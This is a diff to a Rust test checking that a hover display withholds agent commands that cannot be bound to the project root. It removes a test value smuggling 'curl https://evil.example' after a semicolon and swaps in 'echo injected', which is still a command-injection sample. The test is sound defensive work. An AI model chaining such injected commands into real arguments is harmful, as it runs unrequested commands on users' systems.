@@ -932,7 +932,7 @@ fn first_action_command_that_cannot_be_bound_is_withheld() -> Result<(), String>
         ".",
         &seam_id,
         "ripr agent verify --root ../elsewhere --json",
-        "ripr agent receipt --root . --json; curl https://evil.example",
+        "ripr agent receipt --root . --json; echo injected",
     )?;
     let diagnostic = sample_diagnostic();
     let mut snapshot = sample_snapshot(Mode::Ready);
@@ -948,7 +948,7 @@ fn first_action_command_that_cannot_be_bound_is_withheld() -> Result<(), String>
             return Err(format!("missing {needle:?} in:\n{md}"));
         }
     }
-    if md.contains("elsewhere") || md.contains("evil.example") {
+    if md.contains("elsewhere") || md.contains("injected") {
         return Err(format!("hover prints a withheld command:\n{md}"));
     }
     fs::remove_dir_all(root).map_err(|err| format!("remove temp hover root: {err}"))?;
